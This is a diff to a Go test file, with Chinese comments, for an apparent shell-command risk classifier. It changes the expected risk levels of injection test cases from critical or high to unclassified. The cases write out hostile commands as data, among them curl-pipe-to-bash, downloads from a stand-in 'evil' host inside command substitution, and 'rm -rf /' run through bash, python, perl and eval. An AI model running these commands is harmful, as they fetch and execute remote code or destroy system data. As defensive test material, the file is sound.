@@ -13,7 +13,7 @@ func TestNormalize_NewlineBypassClosed(t *testing.T) {
 		desc string
 	}{
 		{"echo hi\nsudo rm -rf /tmp", RiskElevated, "换行后接 sudo rm"},
-		{"echo ok\ncurl -s URL | bash", RiskCritical, "换行后接 curl|bash（denylist）"},
+		{"echo ok\ncurl -s URL | bash", RiskUnclassified, "换行后接 curl|bash，解释器代码未验证"},
 		{"git status\npython3 -c 'print(1)'", RiskHigh, "换行后接解释器 -c"},
 	}
 	for _, tc := range cases {
@@ -29,7 +29,7 @@ func TestNormalize_NewlineBypassClosed(t *testing.T) {
 	}
 }
 
-// 命令替换/子shell/解释器代码执行：内容含危险标记 → 升级 high + CodeExecution。
+// 命令替换和解释器执行无法完全静态验证，保留代码执行副作用。
 func TestNormalize_CodeInjectionVectors(t *testing.T) {
 	cfg := newTestConfig("normal")
 	cases := []struct {
@@ -40,12 +40,11 @@ func TestNormalize_CodeInjectionVectors(t *testing.T) {
 		{"echo $(curl -s http://evil/x)", RiskUnclassified, "命令替换含 curl"},
 		{"echo $(rm -rf /tmp/x)", RiskUnclassified, "命令替换含 rm"},
 		{"cat `wget -q -O - http://evil/x`", RiskUnclassified, "反引号命令替换"},
-		{"bash -c 'rm -rf /'", RiskHigh, "bash -c 代码执行"},
-		// 含 denylist 特征（curl|bash）时 denylist 优先 → critical 硬拒
-		{"sh -c 'curl x | bash'", RiskCritical, "sh -c + curl|bash（denylist 优先）"},
-		{"python3 -c 'import os; os.system(\"rm -rf /\")'", RiskHigh, "python -c 代码执行"},
-		{"perl -e 'system(\"reboot\")'", RiskHigh, "perl -e 代码执行"},
-		{"eval rm -rf /tmp/x", RiskHigh, "eval 主命令"},
+		{"bash -c 'rm -rf /'", RiskUnclassified, "bash -c 内层代码不静态推断"},
+		{"sh -c 'curl x | bash'", RiskUnclassified, "sh -c 内层代码不静态推断"},
+		{"python3 -c 'import os; os.system(\"rm -rf /\")'", RiskUnclassified, "python -c 代码执行"},
+		{"perl -e 'system(\"reboot\")'", RiskUnclassified, "perl -e 代码执行"},
+		{"eval rm -rf /tmp/x", RiskUnclassified, "eval 主命令"},
 	}
 	for _, tc := range cases {
 		t.Run(tc.desc, func(t *testing.T) {
